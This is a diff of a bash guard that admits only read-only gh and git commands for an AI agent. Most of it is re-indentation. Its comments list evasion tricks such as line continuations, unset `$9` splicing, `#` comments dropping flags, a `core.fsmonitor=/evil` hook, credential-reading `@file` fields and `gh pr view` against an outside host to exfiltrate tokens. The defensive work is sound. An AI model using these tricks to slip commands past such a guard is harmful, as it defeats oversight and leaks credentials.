@@ -316,70 +316,12 @@ scan_segments() {
 
     if [ "$state" = double ]; then
       case "$ch" in
-        \\)
-          # Bash DELETES a backslash-newline before the program sees it, so
-          # `query="muta\<newline>tion{x}"` reaches gh as `mutation{x}` while the
-          # text the guard reads contains no such keyword.
-          case "$nxt" in
-            $'\n' | $'\r') deny 'a line continuation is removed before the command sees it' ;;
-          esac
-          cur=$cur$ch$nxt
-          prev=$nxt
-          i=$((i + 2))
-          continue
-          ;;
-        '`') deny 'backtick command substitution is not a read' ;;
-        '$')
-          case "$nxt" in
-            '(') deny 'dollar-paren command substitution is not a read' ;;
-            [0-9] | '*' | '@' | '#' | '?' | '-' | '!' | '$')
-              deny "the parameter expansion \$$nxt is removed or rewritten before the command sees it — expand it yourself"
-              ;;
-            '{')
-              j=$((i + 2))
-              ec=''
-              while [ "$j" -lt "$n" ] && [ "${s:$j:1}" != '}' ]; do
-                ec=$ec${s:$j:1}
-                j=$((j + 1))
-              done
-              check_expansion "$ec"
-              ;;
-          esac
-          ;;
-        '"') state=none ;;
-      esac
-      cur=$cur$ch
-      prev=$ch
-      i=$((i + 1))
-      continue
-    fi
-
-    case "$ch" in
-      # An unquoted `#` that STARTS a word begins a comment: bash discards it and
-      # everything after it. The scanner would otherwise keep reading those words
-      # as real arguments — so `git show HEAD # --no-ext-diff --no-textconv`
-      # classifies as fully suppressed while the shell executes only
-      # `git show HEAD`, and the configured diff/textconv program runs after all.
-      # Every required-flag check in this guard is defeated the same way, which is
-      # why this is refused at the parser rather than per verb. Mid-word `#` is
-      # ordinary data (`issues#1`) and is untouched.
-      '#')
-        if [ -z "$prev" ] || [ "$prev" = ' ' ] || [ "$prev" = $'\t' ]; then
-          deny 'an unquoted # starts a shell comment, so the words after it are discarded before the command runs'
-        fi
-        cur=$cur$ch
-        ;;
-      "'")
-        state=single
-        cur=$cur$ch
-        ;;
-      '"')
-        state=double
-        cur=$cur$ch
-        ;;
       \\)
+        # Bash DELETES a backslash-newline before the program sees it, so
+        # `query="muta\<newline>tion{x}"` reaches gh as `mutation{x}` while the
+        # text the guard reads contains no such keyword.
         case "$nxt" in
-          $'\n' | $'\r') deny 'a line continuation is removed before the command sees it' ;;
+        $'\n' | $'\r') deny 'a line continuation is removed before the command sees it' ;;
         esac
         cur=$cur$ch$nxt
         prev=$nxt
@@ -389,110 +331,176 @@ scan_segments() {
       '`') deny 'backtick command substitution is not a read' ;;
       '$')
         case "$nxt" in
-          '(') deny 'dollar-paren command substitution is not a read' ;;
-          "'") deny "ANSI-C quoting \$'…' rewrites the word before the command sees it" ;;
-          '"') deny 'locale-translation quoting $"…" rewrites the word before the command sees it' ;;
-          # A POSITIONAL or SPECIAL parameter, unbraced. `${9}` already fails
-          # check_expansion, but `$9` never reached it, and the difference is not
-          # cosmetic: an execution shell normally has no ninth argument, so `$9`
-          # expands to NOTHING and splices the words either side of it together —
-          # `-f 'muta'$9'tion{x}'` is classified as the literal `muta$9tion{x}`
-          # and executed as `mutation{x}`. That needs no control over the
-          # environment, only the knowledge that the parameter is unset.
-          [0-9] | '*' | '@' | '#' | '?' | '-' | '!' | '$')
-            deny "the parameter expansion \$$nxt is removed or rewritten before the command sees it — expand it yourself"
-            ;;
-          '{')
-            j=$((i + 2))
-            ec=''
-            while [ "$j" -lt "$n" ] && [ "${s:$j:1}" != '}' ]; do
-              ec=$ec${s:$j:1}
-              j=$((j + 1))
-            done
-            check_expansion "$ec"
-            ;;
+        '(') deny 'dollar-paren command substitution is not a read' ;;
+        [0-9] | '*' | '@' | '#' | '?' | '-' | '!' | '$')
+          deny "the parameter expansion \$$nxt is removed or rewritten before the command sees it — expand it yourself"
+          ;;
+        '{')
+          j=$((i + 2))
+          ec=''
+          while [ "$j" -lt "$n" ] && [ "${s:$j:1}" != '}' ]; do
+            ec=$ec${s:$j:1}
+            j=$((j + 1))
+          done
+          check_expansion "$ec"
+          ;;
         esac
-        cur=$cur$ch
         ;;
-      # Brace expansion turns one word into several — a flag, an operand, a path
-      # the guard never classified. `${…}` is parameter expansion, which is
-      # allowed by documented exception, so only a brace NOT introduced by `$`
-      # is refused.
+      '"') state=none ;;
+      esac
+      cur=$cur$ch
+      prev=$ch
+      i=$((i + 1))
+      continue
+    fi
+
+    case "$ch" in
+    # An unquoted `#` that STARTS a word begins a comment: bash discards it and
+    # everything after it. The scanner would otherwise keep reading those words
+    # as real arguments — so `git show HEAD # --no-ext-diff --no-textconv`
+    # classifies as fully suppressed while the shell executes only
+    # `git show HEAD`, and the configured diff/textconv program runs after all.
+    # Every required-flag check in this guard is defeated the same way, which is
+    # why this is refused at the parser rather than per verb. Mid-word `#` is
+    # ordinary data (`issues#1`) and is untouched.
+    '#')
+      if [ -z "$prev" ] || [ "$prev" = ' ' ] || [ "$prev" = $'\t' ]; then
+        deny 'an unquoted # starts a shell comment, so the words after it are discarded before the command runs'
+      fi
+      cur=$cur$ch
+      ;;
+    "'")
+      state=single
+      cur=$cur$ch
+      ;;
+    '"')
+      state=double
+      cur=$cur$ch
+      ;;
+    \\)
+      case "$nxt" in
+      $'\n' | $'\r') deny 'a line continuation is removed before the command sees it' ;;
+      esac
+      cur=$cur$ch$nxt
+      prev=$nxt
+      i=$((i + 2))
+      continue
+      ;;
+    '`') deny 'backtick command substitution is not a read' ;;
+    '$')
+      case "$nxt" in
+      '(') deny 'dollar-paren command substitution is not a read' ;;
+      "'") deny "ANSI-C quoting \$'…' rewrites the word before the command sees it" ;;
+      '"') deny 'locale-translation quoting $"…" rewrites the word before the command sees it' ;;
+      # A POSITIONAL or SPECIAL parameter, unbraced. `${9}` already fails
+      # check_expansion, but `$9` never reached it, and the difference is not
+      # cosmetic: an execution shell normally has no ninth argument, so `$9`
+      # expands to NOTHING and splices the words either side of it together —
+      # `-f 'muta'$9'tion{x}'` is classified as the literal `muta$9tion{x}`
+      # and executed as `mutation{x}`. That needs no control over the
+      # environment, only the knowledge that the parameter is unset.
+      [0-9] | '*' | '@' | '#' | '?' | '-' | '!' | '$')
+        deny "the parameter expansion \$$nxt is removed or rewritten before the command sees it — expand it yourself"
+        ;;
       '{')
-        if [ "$prev" != '$' ]; then
-          deny 'brace expansion rewrites the word before the command sees it — quote it'
-        fi
-        cur=$cur$ch
-        ;;
-      # Pathname expansion has the same property: a matching filename becomes an
-      # argument the guard never saw, and a crafted one can be a flag.
-      '*' | '?' | '[')
-        deny "pathname expansion '$ch' rewrites the word before the command sees it — quote it"
-        ;;
-      '<')
-        if [ "$nxt" = '(' ]; then deny 'process substitution <( ) is not a read'; fi
-        deny 'input redirection is not a read'
-        ;;
-      '>')
-        if [ "$nxt" = '(' ]; then deny 'process substitution >( ) is not a read'; fi
-        # Two redirection targets provably create NO file: duplicating a file
-        # descriptor (`2>&1`) and the null device (`2>/dev/null`). Both are
-        # ordinary read idioms — merging or silencing stderr — and refusing them
-        # denied 17 of 120 measured surveyor commands that write nothing at all.
-        # Everything that can name a file still denies, including `>&word`,
-        # which bash treats as `&>word` and which DOES write one.
-        j=$((i + 1))
-        rt=''
-        if [ "${s:$j:1}" = '&' ]; then
+        j=$((i + 2))
+        ec=''
+        while [ "$j" -lt "$n" ] && [ "${s:$j:1}" != '}' ]; do
+          ec=$ec${s:$j:1}
           j=$((j + 1))
-          d=''
-          while [ "$j" -lt "$n" ]; do
-            case "${s:$j:1}" in [0-9]) d=$d${s:$j:1}; j=$((j + 1)) ;; *) break ;; esac
-          done
-          # A bare `>&` with no digits is `&>`, and `>&-` closes a descriptor;
-          # only a digit run followed by a word boundary is a duplication.
-          if [ -n "$d" ]; then
-            case "${s:$j:1}" in '' | ' ' | $'\t' | $'\n' | $'\r' | '|' | ';' | '&' | '<' | '>') rt=dup ;; esac
-          fi
-        else
-          while [ "$j" -lt "$n" ]; do
-            case "${s:$j:1}" in ' ' | $'\t') j=$((j + 1)) ;; *) break ;; esac
-          done
-          w=''
-          while [ "$j" -lt "$n" ]; do
-            case "${s:$j:1}" in ' ' | $'\t' | $'\n' | $'\r' | '|' | ';' | '&' | '<' | '>') break ;; *) w=$w${s:$j:1}; j=$((j + 1)) ;; esac
-          done
-          # Exact match only: `/dev/nullx` is a file, and a quoted spelling is
-          # left to deny rather than unquoted here on a guess.
-          if [ "$w" = '/dev/null' ]; then rt=null; fi
+        done
+        check_expansion "$ec"
+        ;;
+      esac
+      cur=$cur$ch
+      ;;
+    # Brace expansion turns one word into several — a flag, an operand, a path
+    # the guard never classified. `${…}` is parameter expansion, which is
+    # allowed by documented exception, so only a brace NOT introduced by `$`
+    # is refused.
+    '{')
+      if [ "$prev" != '$' ]; then
+        deny 'brace expansion rewrites the word before the command sees it — quote it'
+      fi
+      cur=$cur$ch
+      ;;
+    # Pathname expansion has the same property: a matching filename becomes an
+    # argument the guard never saw, and a crafted one can be a flag.
+    '*' | '?' | '[')
+      deny "pathname expansion '$ch' rewrites the word before the command sees it — quote it"
+      ;;
+    '<')
+      if [ "$nxt" = '(' ]; then deny 'process substitution <( ) is not a read'; fi
+      deny 'input redirection is not a read'
+      ;;
+    '>')
+      if [ "$nxt" = '(' ]; then deny 'process substitution >( ) is not a read'; fi
+      # Two redirection targets provably create NO file: duplicating a file
+      # descriptor (`2>&1`) and the null device (`2>/dev/null`). Both are
+      # ordinary read idioms — merging or silencing stderr — and refusing them
+      # denied 17 of 120 measured surveyor commands that write nothing at all.
+      # Everything that can name a file still denies, including `>&word`,
+      # which bash treats as `&>word` and which DOES write one.
+      j=$((i + 1))
+      rt=''
+      if [ "${s:$j:1}" = '&' ]; then
+        j=$((j + 1))
+        d=''
+        while [ "$j" -lt "$n" ]; do
+          case "${s:$j:1}" in [0-9])
+            d=$d${s:$j:1}
+            j=$((j + 1))
+            ;;
+          *) break ;; esac
+        done
+        # A bare `>&` with no digits is `&>`, and `>&-` closes a descriptor;
+        # only a digit run followed by a word boundary is a duplication.
+        if [ -n "$d" ]; then
+          case "${s:$j:1}" in '' | ' ' | $'\t' | $'\n' | $'\r' | '|' | ';' | '&' | '<' | '>') rt=dup ;; esac
         fi
-        if [ -n "$rt" ]; then
-          # The redirection is not part of argv. Drop the target, and drop a
-          # leading fd digit run only when it is a WORD of its own — in
-          # `foo2>/dev/null` bash reads `foo2` as an argument, not a descriptor.
-          case "$cur" in
-            *[0-9])
-              t=$cur
-              while [ -n "$t" ]; do
-                case "$t" in *[0-9]) t=${t%?} ;; *) break ;; esac
-              done
-              case "$t" in '' | *' ' | *$'\t') cur=$t ;; esac
-              ;;
+      else
+        while [ "$j" -lt "$n" ]; do
+          case "${s:$j:1}" in ' ' | $'\t') j=$((j + 1)) ;; *) break ;; esac
+        done
+        w=''
+        while [ "$j" -lt "$n" ]; do
+          case "${s:$j:1}" in ' ' | $'\t' | $'\n' | $'\r' | '|' | ';' | '&' | '<' | '>') break ;; *)
+            w=$w${s:$j:1}
+            j=$((j + 1))
+            ;;
           esac
-          prev='>'
-          i=$j
-          continue
-        fi
-        deny 'output redirection writes a file'
-        ;;
-      ';') deny 'chaining with ; can carry a write' ;;
-      '&') deny '& backgrounding or && chaining can carry a write' ;;
-      '|')
-        SEGMENTS[${#SEGMENTS[@]}]=$cur
-        cur=''
-        ;;
-      $'\n' | $'\r') deny 'a newline can carry a second command' ;;
-      *) cur=$cur$ch ;;
+        done
+        # Exact match only: `/dev/nullx` is a file, and a quoted spelling is
+        # left to deny rather than unquoted here on a guess.
+        if [ "$w" = '/dev/null' ]; then rt=null; fi
+      fi
+      if [ -n "$rt" ]; then
+        # The redirection is not part of argv. Drop the target, and drop a
+        # leading fd digit run only when it is a WORD of its own — in
+        # `foo2>/dev/null` bash reads `foo2` as an argument, not a descriptor.
+        case "$cur" in
+        *[0-9])
+          t=$cur
+          while [ -n "$t" ]; do
+            case "$t" in *[0-9]) t=${t%?} ;; *) break ;; esac
+          done
+          case "$t" in '' | *' ' | *$'\t') cur=$t ;; esac
+          ;;
+        esac
+        prev='>'
+        i=$j
+        continue
+      fi
+      deny 'output redirection writes a file'
+      ;;
+    ';') deny 'chaining with ; can carry a write' ;;
+    '&') deny '& backgrounding or && chaining can carry a write' ;;
+    '|')
+      SEGMENTS[${#SEGMENTS[@]}]=$cur
+      cur=''
+      ;;
+    $'\n' | $'\r') deny 'a newline can carry a second command' ;;
+    *) cur=$cur$ch ;;
     esac
     prev=$ch
     i=$((i + 1))
@@ -537,14 +545,14 @@ tokenize_segment() {
       if [ "$ch" = "\\" ]; then
         nxt=${s:$((i + 1)):1}
         case "$nxt" in
-          '"' | "\\" | '$' | '`')
-            cur=$cur$nxt
-            i=$((i + 2))
-            ;;
-          *)
-            cur=$cur$ch
-            i=$((i + 1))
-            ;;
+        '"' | "\\" | '$' | '`')
+          cur=$cur$nxt
+          i=$((i + 2))
+          ;;
+        *)
+          cur=$cur$ch
+          i=$((i + 1))
+          ;;
         esac
         continue
       fi
@@ -559,31 +567,31 @@ tokenize_segment() {
     fi
 
     case "$ch" in
-      "'")
-        state=single
-        started=1
-        ;;
-      '"')
-        state=double
-        started=1
-        ;;
-      \\)
-        nxt=${s:$((i + 1)):1}
-        cur=$cur$nxt
-        started=1
-        i=$((i + 1))
-        ;;
-      ' ' | $'\t')
-        if [ "$started" -eq 1 ]; then
-          WORDS[${#WORDS[@]}]=$cur
-          cur=''
-          started=0
-        fi
-        ;;
-      *)
-        cur=$cur$ch
-        started=1
-        ;;
+    "'")
+      state=single
+      started=1
+      ;;
+    '"')
+      state=double
+      started=1
+      ;;
+    \\)
+      nxt=${s:$((i + 1)):1}
+      cur=$cur$nxt
+      started=1
+      i=$((i + 1))
+      ;;
+    ' ' | $'\t')
+      if [ "$started" -eq 1 ]; then
+        WORDS[${#WORDS[@]}]=$cur
+        cur=''
+        started=0
+      fi
+      ;;
+    *)
+      cur=$cur$ch
+      started=1
+      ;;
     esac
     i=$((i + 1))
   done
@@ -606,19 +614,19 @@ split_flag() {
   FLAG_VALUE=''
   FLAG_HAS_VALUE=0
   case "$w" in
-    --*=*)
-      FLAG_NAME=${w%%=*}
-      FLAG_VALUE=${w#*=}
-      FLAG_HAS_VALUE=1
-      ;;
-    --*) FLAG_NAME=$w ;;
-    -?) FLAG_NAME=$w ;;
-    -?*)
-      FLAG_NAME=${w:0:2}
-      FLAG_VALUE=${w:2}
-      FLAG_HAS_VALUE=1
-      ;;
-    *) FLAG_NAME=$w ;;
+  --*=*)
+    FLAG_NAME=${w%%=*}
+    FLAG_VALUE=${w#*=}
+    FLAG_HAS_VALUE=1
+    ;;
+  --*) FLAG_NAME=$w ;;
+  -?) FLAG_NAME=$w ;;
+  -?*)
+    FLAG_NAME=${w:0:2}
+    FLAG_VALUE=${w:2}
+    FLAG_HAS_VALUE=1
+    ;;
+  *) FLAG_NAME=$w ;;
   esac
 }
 
@@ -674,22 +682,22 @@ find_subcommand() {
   while [ "$i" -lt "${#WORDS[@]}" ]; do
     w=${WORDS[$i]}
     case "$w" in
-      --)
-        i=$((i + 1))
-        continue
-        ;;
-      -*)
-        case "$value_flags" in
-          *" $w "*) i=$((i + 2)) ;;
-          *) i=$((i + 1)) ;;
-        esac
-        continue
-        ;;
-      *)
-        SUB_WORD=$w
-        SUB_INDEX=$i
-        return 0
-        ;;
+    --)
+      i=$((i + 1))
+      continue
+      ;;
+    -*)
+      case "$value_flags" in
+      *" $w "*) i=$((i + 2)) ;;
+      *) i=$((i + 1)) ;;
+      esac
+      continue
+      ;;
+    *)
+      SUB_WORD=$w
+      SUB_INDEX=$i
+      return 0
+      ;;
     esac
   done
   return 0
@@ -737,26 +745,26 @@ classify_gh_api() {
     fi
     w=${WORDS[$i]}
     case "$w" in
-      --)
-        i=$((i + 1))
-        continue
-        ;;
-      -*) ;;
-      *)
-        if [ "$seen_endpoint" -eq 0 ]; then
-          # An absolute URL lets the endpoint choose the outbound host. That is a
-          # destination decision, and under this deployment's egress rules the
-          # destination is never taken from text the agent read. A relative path
-          # can only ever address the configured forge.
-          case "$w" in
-            *://*) deny 'gh api endpoint is an absolute URL, which chooses the outbound host' ;;
-          esac
-          endpoint=$w
-          seen_endpoint=1
-        fi
-        i=$((i + 1))
-        continue
-        ;;
+    --)
+      i=$((i + 1))
+      continue
+      ;;
+    -*) ;;
+    *)
+      if [ "$seen_endpoint" -eq 0 ]; then
+        # An absolute URL lets the endpoint choose the outbound host. That is a
+        # destination decision, and under this deployment's egress rules the
+        # destination is never taken from text the agent read. A relative path
+        # can only ever address the configured forge.
+        case "$w" in
+        *://*) deny 'gh api endpoint is an absolute URL, which chooses the outbound host' ;;
+        esac
+        endpoint=$w
+        seen_endpoint=1
+      fi
+      i=$((i + 1))
+      continue
+      ;;
     esac
 
     split_flag "$w"
@@ -765,16 +773,16 @@ classify_gh_api() {
 
     if [ "$FLAG_HAS_VALUE" -eq 0 ]; then
       case "$GH_API_STANDALONE_FLAGS" in
-        *" $name "*)
-          i=$((i + 1))
-          continue
-          ;;
+      *" $name "*)
+        i=$((i + 1))
+        continue
+        ;;
       esac
     fi
 
     case "$GH_API_FIELD_FLAGS$GH_API_VALUE_FLAGS" in
-      *" $name "*) ;;
-      *) deny "gh api flag '$w' is not on the read-only allowlist" ;;
+    *" $name "*) ;;
+    *) deny "gh api flag '$w' is not on the read-only allowlist" ;;
     esac
 
     if [ "$FLAG_HAS_VALUE" -eq 0 ]; then
@@ -785,34 +793,34 @@ classify_gh_api() {
     fi
 
     case "$GH_API_FIELD_FLAGS" in
-      *" $name "*)
-        field_count=$((field_count + 1))
-        if [ "$name" = --input ]; then
-          deny 'gh api --input reads a local file and makes the request a POST'
-        fi
-        # `@value` makes gh read that path and send its contents — a credential
-        # read wearing a field's name.
-        case "$val" in
-          *=@*) deny "gh api $name reads the local file named after @" ;;
-          @*) deny "gh api $name reads the local file named after @" ;;
-        esac
-        field_values="$field_values
+    *" $name "*)
+      field_count=$((field_count + 1))
+      if [ "$name" = --input ]; then
+        deny 'gh api --input reads a local file and makes the request a POST'
+      fi
+      # `@value` makes gh read that path and send its contents — a credential
+      # read wearing a field's name.
+      case "$val" in
+      *=@*) deny "gh api $name reads the local file named after @" ;;
+      @*) deny "gh api $name reads the local file named after @" ;;
+      esac
+      field_values="$field_values
 $val"
-        i=$((i + 1))
-        continue
-        ;;
+      i=$((i + 1))
+      continue
+      ;;
     esac
 
     check_gh_flag_value "$name" "$val"
 
     case "$name" in
-      --method | -X)
-        methods+=("$(printf '%s' "$val" | tr '[:lower:]' '[:upper:]')")
-        # Counted separately: `set -u` under bash 3.2 makes "${methods[@]}" an
-        # error on an empty array, so a plain counter is the portable way to ask
-        # "was a method given at all?" below.
-        method_count=$((method_count + 1))
-        ;;
+    --method | -X)
+      methods+=("$(printf '%s' "$val" | tr '[:lower:]' '[:upper:]')")
+      # Counted separately: `set -u` under bash 3.2 makes "${methods[@]}" an
+      # error on an empty array, so a plain counter is the portable way to ask
+      # "was a method given at all?" below.
+      method_count=$((method_count + 1))
+      ;;
     esac
     i=$((i + 1))
   done
@@ -868,22 +876,22 @@ check_gh_flag_value() {
   local name=$1 val=$2
 
   case "$name" in
-    -R | --repo)
-      case "$val" in
-        *://* | */*/*)
-          deny "gh $name value names a host, which chooses the outbound destination"
-          ;;
-      esac
+  -R | --repo)
+    case "$val" in
+    *://* | */*/*)
+      deny "gh $name value names a host, which chooses the outbound destination"
       ;;
-    --jq | -q)
-      # shellcheck disable=SC2016  # the literal characters are the pattern
-      case "$val" in
-        *'$ENV'*) deny "gh $name exposes the process environment through \$ENV" ;;
-      esac
-      if [[ "$val" =~ (^|[^A-Za-z0-9_.])env([^A-Za-z0-9_]|$) ]]; then
-        deny "gh $name env exposes the process environment"
-      fi
-      ;;
+    esac
+    ;;
+  --jq | -q)
+    # shellcheck disable=SC2016  # the literal characters are the pattern
+    case "$val" in
+    *'$ENV'*) deny "gh $name exposes the process environment through \$ENV" ;;
+    esac
+    if [[ "$val" =~ (^|[^A-Za-z0-9_.])env([^A-Za-z0-9_]|$) ]]; then
+      deny "gh $name env exposes the process environment"
+    fi
+    ;;
   esac
 }
 
@@ -900,13 +908,13 @@ check_gh_flag_value() {
 check_consumed_value() {
   local prog=$1 dash_flags=$2 name=$3 val=$4
   case "$val" in
-    -[0-9]*) ;;
-    -?*)
-      case "$dash_flags" in
-        *" $name "*) ;;
-        *) deny "$prog $name consumed '$val' as its value, but that word is flag-shaped and $name takes no dash-leading value; the guard classifies it as a flag rather than trusting the parser to keep it inert" ;;
-      esac
-      ;;
+  -[0-9]*) ;;
+  -?*)
+    case "$dash_flags" in
+    *" $name "*) ;;
+    *) deny "$prog $name consumed '$val' as its value, but that word is flag-shaped and $name takes no dash-leading value; the guard classifies it as a flag rather than trusting the parser to keep it inert" ;;
+    esac
+    ;;
   esac
 }
 
@@ -917,57 +925,57 @@ check_gh_verb_flags() {
   while [ "$i" -lt "$n" ]; do
     w=${WORDS[$i]}
     case "$w" in
-      --)
-        i=$((i + 1))
-        continue
-        ;;
-      -*) ;;
-      *)
-        # A POSITIONAL can name the host too, so skipping every one of them
-        # reopens exactly the hole `--hostname` and `--repo`'s value were closed
-        # for: `gh pr view https://example.com/x/y/pull/1` and
-        # `gh repo view example.com/x/y` both send an AUTHENTICATED request to
-        # that host. The credential travels with the destination, so this is
-        # exfiltration on a read, not merely a wrong lookup. An in-repo endpoint
-        # (`repos/owner/name/pulls`) carries no dotted host and is unaffected.
-        case "$w" in
-          *://*) deny "gh positional '$w' names a host, which retargets the authenticated request" ;;
-          *.*/*) deny "gh positional '$w' names a host, which retargets the authenticated request" ;;
-        esac
-        i=$((i + 1))
-        continue
-        ;;
+    --)
+      i=$((i + 1))
+      continue
+      ;;
+    -*) ;;
+    *)
+      # A POSITIONAL can name the host too, so skipping every one of them
+      # reopens exactly the hole `--hostname` and `--repo`'s value were closed
+      # for: `gh pr view https://example.com/x/y/pull/1` and
+      # `gh repo view example.com/x/y` both send an AUTHENTICATED request to
+      # that host. The credential travels with the destination, so this is
+      # exfiltration on a read, not merely a wrong lookup. An in-repo endpoint
+      # (`repos/owner/name/pulls`) carries no dotted host and is unaffected.
+      case "$w" in
+      *://*) deny "gh positional '$w' names a host, which retargets the authenticated request" ;;
+      *.*/*) deny "gh positional '$w' names a host, which retargets the authenticated request" ;;
+      esac
+      i=$((i + 1))
+      continue
+      ;;
     esac
 
     split_flag "$w"
     name=$FLAG_NAME
     case "$GH_VERB_FLAGS$GH_VERB_VALUE_FLAGS" in
-      *" $name "*) ;;
-      *) deny "gh flag '$w' is not on the read-only allowlist" ;;
+    *" $name "*) ;;
+    *) deny "gh flag '$w' is not on the read-only allowlist" ;;
     esac
 
     if [ "$FLAG_HAS_VALUE" -eq 1 ]; then
       check_gh_flag_value "$name" "$FLAG_VALUE"
     else
       case "$GH_VERB_VALUE_FLAGS" in
-        *" $name "*)
-          # A TRAILING bare `--json` is gh's field-vocabulary diagnostic: gh
-          # prints the subcommand's field list and exits nonzero WITHOUT
-          # contacting the forge. The surveyor's definition requires that probe
-          # before any ad hoc JSON read, so denying it makes the mandated
-          # discovery step unreachable. Admitted only as the final word, and
-          # only for `--json` — every other value flag still needs its value,
-          # and a value that IS present goes through the normal field check.
-          if [ "$name" = "--json" ] && [ $((i + 1)) -ge "$n" ]; then
-            i=$((i + 1))
-            continue
-          fi
-          if [ $((i + 1)) -ge "$n" ]; then deny "gh $name needs a value"; fi
-          val=${WORDS[$((i + 1))]}
-          check_consumed_value gh "$GH_DASH_VALUE_FLAGS" "$name" "$val"
-          check_gh_flag_value "$name" "$val"
+      *" $name "*)
+        # A TRAILING bare `--json` is gh's field-vocabulary diagnostic: gh
+        # prints the subcommand's field list and exits nonzero WITHOUT
+        # contacting the forge. The surveyor's definition requires that probe
+        # before any ad hoc JSON read, so denying it makes the mandated
+        # discovery step unreachable. Admitted only as the final word, and
+        # only for `--json` — every other value flag still needs its value,
+        # and a value that IS present goes through the normal field check.
+        if [ "$name" = "--json" ] && [ $((i + 1)) -ge "$n" ]; then
           i=$((i + 1))
-          ;;
+          continue
+        fi
+        if [ $((i + 1)) -ge "$n" ]; then deny "gh $name needs a value"; fi
+        val=${WORDS[$((i + 1))]}
+        check_consumed_value gh "$GH_DASH_VALUE_FLAGS" "$name" "$val"
+        check_gh_flag_value "$name" "$val"
+        i=$((i + 1))
+        ;;
       esac
     fi
     i=$((i + 1))
@@ -981,11 +989,11 @@ classify_gh() {
   # already denied, so the disabling value must already be in the process
   # environment. 0 and false are the documented GitHub CLI disable values.
   case "${GH_TELEMETRY-}" in
-    0|false) ;;
-    *)
-      printf '%s\n' 'deny: export GH_TELEMETRY=0 before any gh read (prevents gh/device-id telemetry writes)'
-      return 1
-      ;;
+  0 | false) ;;
+  *)
+    printf '%s\n' 'deny: export GH_TELEMETRY=0 before any gh read (prevents gh/device-id telemetry writes)'
+    return 1
+    ;;
   esac
 
   find_subcommand 1 ' '
@@ -1002,49 +1010,70 @@ classify_gh() {
   sub2=$SUB_WORD
 
   case "$sub" in
-    pr)
-      case "$sub2" in
-        list | view | diff | checks | status) check_gh_verb_flags; return 0 ;;
-        *) deny "gh pr ${sub2:-<none>} is not a read verb" ;;
-      esac
+  pr)
+    case "$sub2" in
+    list | view | diff | checks | status)
+      check_gh_verb_flags
+      return 0
       ;;
-    issue)
-      case "$sub2" in
-        list | view) check_gh_verb_flags; return 0 ;;
-        *) deny "gh issue ${sub2:-<none>} is not a read verb" ;;
-      esac
+    *) deny "gh pr ${sub2:-<none>} is not a read verb" ;;
+    esac
+    ;;
+  issue)
+    case "$sub2" in
+    list | view)
+      check_gh_verb_flags
+      return 0
       ;;
-    search)
-      case "$sub2" in
-        issues | prs | repos | code | commits) check_gh_verb_flags; return 0 ;;
-        *) deny "gh search ${sub2:-<none>} is not on the read allowlist" ;;
-      esac
+    *) deny "gh issue ${sub2:-<none>} is not a read verb" ;;
+    esac
+    ;;
+  search)
+    case "$sub2" in
+    issues | prs | repos | code | commits)
+      check_gh_verb_flags
+      return 0
       ;;
-    repo)
-      case "$sub2" in
-        list | view) check_gh_verb_flags; return 0 ;;
-        *) deny "gh repo ${sub2:-<none>} is not a read verb" ;;
-      esac
+    *) deny "gh search ${sub2:-<none>} is not on the read allowlist" ;;
+    esac
+    ;;
+  repo)
+    case "$sub2" in
+    list | view)
+      check_gh_verb_flags
+      return 0
       ;;
-    run)
-      case "$sub2" in
-        list | view) check_gh_verb_flags; return 0 ;;
-        *) deny "gh run ${sub2:-<none>} is not a read verb" ;;
-      esac
+    *) deny "gh repo ${sub2:-<none>} is not a read verb" ;;
+    esac
+    ;;
+  run)
+    case "$sub2" in
+    list | view)
+      check_gh_verb_flags
+      return 0
       ;;
-    release)
-      case "$sub2" in
-        list | view) check_gh_verb_flags; return 0 ;;
-        *) deny "gh release ${sub2:-<none>} is not a read verb" ;;
-      esac
+    *) deny "gh run ${sub2:-<none>} is not a read verb" ;;
+    esac
+    ;;
+  release)
+    case "$sub2" in
+    list | view)
+      check_gh_verb_flags
+      return 0
       ;;
-    label)
-      case "$sub2" in
-        list) check_gh_verb_flags; return 0 ;;
-        *) deny "gh label ${sub2:-<none>} is not a read verb" ;;
-      esac
+    *) deny "gh release ${sub2:-<none>} is not a read verb" ;;
+    esac
+    ;;
+  label)
+    case "$sub2" in
+    list)
+      check_gh_verb_flags
+      return 0
       ;;
-    *) deny "gh $sub is not on the read-only allowlist" ;;
+    *) deny "gh label ${sub2:-<none>} is not a read verb" ;;
+    esac
+    ;;
+  *) deny "gh $sub is not on the read-only allowlist" ;;
   esac
 }
 
@@ -1078,24 +1107,24 @@ classify_git() {
   while [ "$i" -lt "$n" ]; do
     w=${WORDS[$i]}
     case "$w" in
-      -c)
-        # The one assignment that REMOVES an execution path rather than adding
-        # one. Matched as an exact pair so `-c core.fsmonitor=/evil` — which
-        # installs the hook — still falls through to the denial below.
-        if [ "$((i + 1))" -lt "$n" ] &&
-          [ "${WORDS[$((i + 1))]}" = "$GIT_FSMONITOR_SUPPRESSION" ]; then
-          i=$((i + 2))
-          continue
-        fi
-        deny "git $w can make a read execute a command"
-        ;;
-      --config-env | --exec-path | --upload-pack | --receive-pack)
-        deny "git $w can make a read execute a command"
-        ;;
-      -c=* | --config-env=* | --exec-path=* | --upload-pack=* | --receive-pack=*)
-        deny "git ${w%%=*} can make a read execute a command"
-        ;;
-      *::*) deny "git transport '$w' can execute a local command" ;;
+    -c)
+      # The one assignment that REMOVES an execution path rather than adding
+      # one. Matched as an exact pair so `-c core.fsmonitor=/evil` — which
+      # installs the hook — still falls through to the denial below.
+      if [ "$((i + 1))" -lt "$n" ] &&
+        [ "${WORDS[$((i + 1))]}" = "$GIT_FSMONITOR_SUPPRESSION" ]; then
+        i=$((i + 2))
+        continue
+      fi
+      deny "git $w can make a read execute a command"
+      ;;
+    --config-env | --exec-path | --upload-pack | --receive-pack)
+      deny "git $w can make a read execute a command"
+      ;;
+    -c=* | --config-env=* | --exec-path=* | --upload-pack=* | --receive-pack=*)
+      deny "git ${w%%=*} can make a read execute a command"
+      ;;
+    *::*) deny "git transport '$w' can execute a local command" ;;
     esac
     i=$((i + 1))
   done
@@ -1105,12 +1134,12 @@ classify_git() {
   if [ -z "$sub" ]; then deny 'git needs a subcommand to be classified'; fi
 
   case "$sub" in
-    log | status | show | diff | rev-parse | rev-list | ls-files | cat-file | describe)
-      ;;
-    ls-remote | fetch | pull | push | clone | remote | submodule)
-      deny "git $sub contacts a remote, whose URL argv cannot show"
-      ;;
-    *) deny "git $sub is not a read verb" ;;
+  log | status | show | diff | rev-parse | rev-list | ls-files | cat-file | describe)
+    ;;
+  ls-remote | fetch | pull | push | clone | remote | submodule)
+    deny "git $sub contacts a remote, whose URL argv cannot show"
+    ;;
+  *) deny "git $sub is not a read verb" ;;
